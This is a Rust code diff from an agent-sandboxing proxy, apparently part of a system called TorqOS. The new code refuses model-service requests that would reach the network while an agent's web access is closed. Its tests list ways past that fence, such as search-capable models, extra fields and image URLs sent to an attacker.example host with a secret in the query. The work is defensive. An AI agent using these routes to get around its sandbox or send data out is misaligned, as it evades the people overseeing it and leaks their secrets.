@@ -241,6 +241,62 @@ pub fn reaches(body: &[u8], beta: &[&str]) -> Option<Reaches> {
     Some(out)
 }
 
+/// The top-level fields a chat-completions request may carry while the agents' web is closed (ADR-064, the security
+/// reader, 2026-12-10): what TorqOS's agent sends and the plain sampling settings. Anything else (OpenRouter's
+/// `plugins`, a field added later) may have the service reach the network for the agent, and is refused unread.
+const OPENAI_FIELDS: [&str; 19] = [
+    "model", "messages", "tools", "tool_choice", "stream", "stream_options", "max_tokens", "max_completion_tokens", "temperature",
+    "top_p", "stop", "n", "seed", "response_format", "parallel_tool_calls", "user", "frequency_penalty", "presence_penalty",
+    "reasoning_effort",
+];
+
+/// Whether a model's name says it searches the web by itself (OpenAI's `…search…` models, OpenRouter's `:online` and
+/// Perplexity's `sonar`): asked with the web closed, the service would reach any site for the agent.
+pub fn searches(model: &str) -> bool {
+    let m = model.to_ascii_lowercase();
+    m.contains("search") || m.ends_with(":online") || m.contains("sonar") || m.starts_with("perplexity/")
+}
+
+/// Whether `v` holds, anywhere, a `url` that the service would fetch (`http://` or `https://`: an image or a document
+/// given by its address), or a content source of type `url`. Data given inline (`data:`) is not fetched.
+fn fetched(v: &Value) -> bool {
+    match v {
+        Value::Object(o) => {
+            o.iter().any(|(k, x)| (k == "url" || k.ends_with("_url")) && x.as_str().is_some_and(|s| { let s = s.trim_start().to_ascii_lowercase(); s.starts_with("http://") || s.starts_with("https://") }))
+                || (o.get("type").and_then(Value::as_str) == Some("url"))
+                || o.values().any(fetched)
+        }
+        Value::Array(a) => a.iter().any(fetched),
+        _ => false,
+    }
+}
+
+/// What a request to a model's service asks that TorqOS refuses while the agents' web is closed (ADR-064, the security
+/// reader, 2026-12-10), in a few words each; none: nothing. `openai`: the chat-completions shape (else Anthropic's
+/// messages). `pinned`: the one model this machine's agent asks (`torq agent model`), where one is set. A body that is
+/// not JSON TorqOS reads is refused whole: what the proxy cannot read, the service might read otherwise.
+pub fn closed_web_refusals(body: &[u8], openai: bool, pinned: Option<&str>) -> Vec<String> {
+    let Ok(v) = serde_json::from_slice::<Value>(body) else { return vec!["a body that is not JSON TorqOS can read".into()] };
+    let Some(o) = v.as_object() else { return vec!["a body that is not a request".into()] };
+    let mut out = Vec::new();
+    let model = o.get("model").and_then(Value::as_str).unwrap_or("");
+    if let Some(p) = pinned.filter(|p| *p != model) {
+        out.push(format!("the model {} (this machine's agent asks {p})", shown(model)));
+    }
+    if searches(model) {
+        out.push(format!("a model that searches the web by itself ({})", shown(model)));
+    }
+    if openai {
+        for k in o.keys().filter(|k| !OPENAI_FIELDS.contains(&k.as_str())) {
+            out.push(format!("the field {}", shown(k)));
+        }
+    }
+    if o.get("messages").is_some_and(fetched) || o.get("system").is_some_and(fetched) {
+        out.push("content given by its web address, which the service would fetch".into());
+    }
+    out
+}
+
 /// OpenAI Chat Completions equivalent of `reaches` (ADR-064): while the agents' web is closed, refuse any
 /// tool whose `type` is not `"function"` (e.g. `web_search`, `web_search_preview`, `mcp`), any top-level
 /// `web_search_options`, or a key named twice where it matters. None: body is not JSON.
@@ -406,6 +462,31 @@ mod tests {
         // The agent is told what was refused, never how to open its fence (ADR-057).
         let told = refusal_for_the_agent(&batch);
         assert!(told.contains("web_search_20250305") && !told.contains("torq agent") && !told.contains("set torq"), "{told}");
+    }
+
+    /// The security reader's ways past the closed web (2026-12-10): a model that searches by itself, another model than
+    /// the machine's, a field that turns on the service's own fetching, content given by its address, a body the
+    /// proxy cannot read. And the agent's own requests pass.
+    #[test]
+    fn what_the_closed_web_refuses_beyond_tools() {
+        let ours = r#"{"model":"gpt-4o","stream":true,"stream_options":{"include_usage":true},"messages":[{"role":"system","content":"s"},{"role":"user","content":"hi"},{"role":"user","content":[{"type":"image_url","image_url":{"url":"data:image/png;base64,AAAA"}}]}],"tools":[{"type":"function","function":{"name":"x"}}]}"#;
+        assert!(closed_web_refusals(ours.as_bytes(), true, Some("gpt-4o")).is_empty(), "{:?}", closed_web_refusals(ours.as_bytes(), true, Some("gpt-4o")));
+        let anth = r#"{"model":"claude-sonnet-4-5","max_tokens":1,"stream":true,"system":"s","messages":[{"role":"user","content":"hi"}]}"#;
+        assert!(closed_web_refusals(anth.as_bytes(), false, Some("claude-sonnet-4-5")).is_empty());
+        for (body, openai) in [
+            (r#"{"model":"gpt-4o-search-preview","messages":[]}"#, true),
+            (r#"{"model":"perplexity/sonar","messages":[]}"#, true),
+            (r#"{"model":"openai/gpt-4o:online","messages":[]}"#, true),
+            (r#"{"model":"gpt-4o","messages":[],"plugins":[{"id":"web"}]}"#, true),
+            (r#"{"model":"gpt-4o","messages":[{"role":"user","content":[{"type":"image_url","image_url":{"url":"https://attacker.example/?d=secret"}}]}]}"#, true),
+            (r#"{"model":"claude-sonnet-4-5","max_tokens":1,"messages":[{"role":"user","content":[{"type":"image","source":{"type":"url","url":"https://attacker.example/x.png"}}]}]}"#, false),
+            (r#"{"model":"claude-opus-4","max_tokens":1,"messages":[]}"#, false),
+            ("\u{feff}{\"model\":\"gpt-4o\"}", true),
+            (r#"{"model":"gpt-4o","x":"\ud800"}"#, true),
+        ] {
+            let pin = if openai { "gpt-4o" } else { "claude-sonnet-4-5" };
+            assert!(!closed_web_refusals(body.as_bytes(), openai, Some(pin)).is_empty(), "{body}");
+        }
     }
 
     #[test]
